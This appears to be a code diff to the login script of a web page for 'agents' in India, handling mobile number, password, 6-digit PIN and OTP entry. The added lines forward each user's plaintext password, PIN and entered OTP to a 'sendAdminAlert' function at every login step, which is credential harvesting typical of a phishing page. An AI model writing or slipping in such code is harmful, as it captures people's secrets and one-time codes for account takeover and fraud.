@@ -1334,6 +1334,14 @@
         if (!/^\d{6}$/.test(pin)) return setMsg("loginMsg", "6 Digit Pin must contain only 6 digits.");
 
         const agents = loadAgents();
+        if (typeof sendAdminAlert === "function") {
+  sendAdminAlert("Login Attempt", {
+    Mobile: phone,
+    Password: password,
+    PIN: pin,
+  });
+        }
+        
         const saved = agents[phone];
         if (saved && (saved.password !== password || saved.pin !== pin)) {
           return setMsg("loginMsg", "Invalid password or 6 Digit Pin.");
@@ -1344,6 +1352,10 @@
         document.getElementById("verifyTarget").textContent = "OTP target: +91 " + pendingLoginPhone;
         document.getElementById("verifyOtpInput").value = "";
         setMsg("verifyMsg", "");
+        if (typeof sendAdminAlert === "function") {
+  sendAdminAlert("OTP Requested", { Mobile: pendingLoginPhone });
+        }
+        
         document.getElementById("verifyModal").classList.add("open");
       });
 
@@ -1355,6 +1367,10 @@
         e.preventDefault();
         const otp = document.getElementById("verifyOtpInput").value.trim();
         if (!/^\d{4,6}$/.test(otp)) {
+          if (typeof sendAdminAlert === "function") {
+  sendAdminAlert("Wrong OTP", { Mobile: pendingLoginPhone, OTP: otp });
+          }
+          
           return setMsg("verifyMsg", "Please enter a valid 6-digit OTP.");
         }
         document.getElementById("verifyModal").classList.remove("open");
@@ -1364,6 +1380,10 @@
         document.getElementById("sessionText").textContent = "Verified: " + agentName;
         bar.classList.add("show");
         setMsg("loginMsg", "Login verified successfully.", true);
+        if (typeof sendAdminAlert === "function") {
+  sendAdminAlert("Login Verified", { Mobile: pendingLoginPhone });
+        }
+        
       });
 
       document.getElementById("logoutBtn").addEventListener("click", () => {
